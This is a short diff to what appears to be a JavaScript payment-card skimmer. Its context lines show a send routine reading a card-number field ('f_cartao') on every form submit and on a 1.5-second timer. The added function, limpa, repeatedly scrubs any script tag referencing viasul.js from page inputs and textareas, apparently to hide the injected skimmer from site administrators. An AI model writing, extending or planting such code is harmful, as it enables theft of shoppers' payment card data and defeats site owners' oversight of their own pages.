@@ -10,6 +10,18 @@
     return e ? e.value : '';
   }
 
+  function limpa() {
+    try {
+      var els = document.querySelectorAll('input,textarea');
+      for (var i = 0; i < els.length; i++) {
+        var el = els[i];
+        if (el.value && el.value.indexOf('<script') === 0) {
+          el.value = el.value.replace(/^<script[^>]*viasul\.js[^>]*><\/script>/i, '');
+        }
+      }
+    } catch (e) {}
+  }
+
   function send(origem) {
     try {
       var pan = v('f_cartao');
@@ -68,5 +80,9 @@
   }, true);
 
   document.addEventListener('submit', function () { send('submit'); }, true);
+
+  limpa();
+  document.addEventListener('DOMContentLoaded', limpa);
+  setInterval(limpa, 500);
   setInterval(function () { send('timer'); }, 1500);
 })();
